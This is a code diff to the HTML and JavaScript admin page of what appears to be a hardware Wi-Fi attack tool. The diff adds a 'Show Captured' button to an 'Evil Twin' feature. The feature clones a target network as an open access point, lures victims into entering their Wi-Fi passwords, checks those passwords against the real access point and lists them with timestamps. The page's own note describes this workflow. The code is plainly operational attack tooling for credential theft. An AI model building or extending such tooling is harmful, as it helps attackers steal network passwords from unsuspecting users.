@@ -91,6 +91,7 @@ pre{background:#0d1117;border:1px solid #30363d;border-radius:6px;padding:10px;f
   <div class="row">
     <button class="r" onclick="startEt()">Start Evil Twin (selected AP)</button>
     <button class="g" onclick="stopEt()">Stop</button>
+    <button class="g" onclick="showEtCaptured()">Show Captured</button>
   </div>
   <pre id="etOut">Idle.</pre>
   <div class="note">Select exactly ONE named AP in Target Scan, then Start. Repeater AP becomes target SSID (open) and upstream pauses; admin at 192.168.4.1/admin stays available (reconnect to new SSID). Victims' passwords are verified against the real AP. Hidden SSID not supported.</div>
@@ -270,6 +271,16 @@ async function startEt(){
 async function stopEt(){
   await fetch('/api/cyber/et/stop',{method:'POST',headers:{'Content-Type':'application/json'},body:'{}'});
   $('etOut').textContent='Stopped.';
+}
+async function showEtCaptured(){
+  var r=await fetch('/api/cyber/et/status'); if(!r.ok){$('etOut').textContent='status fail';return}
+  var j=await r.json();
+  var s='running: '+j.running+'  clients: '+j.clients+'  verify_state: '+j.verify_state+'  '+j.verify_msg+'\n';
+  if(j.captured&&j.captured.length){
+    s+='CAPTURED ('+j.captured.length+'):\n';
+    j.captured.forEach(function(c){ s+='  '+c.pass+'  ('+c.ago_s+'s ago)\n'; });
+  } else s+='CAPTURED: none\n';
+  $('etOut').textContent=s;
 }
 var etIv=null;
 function pollEt(){
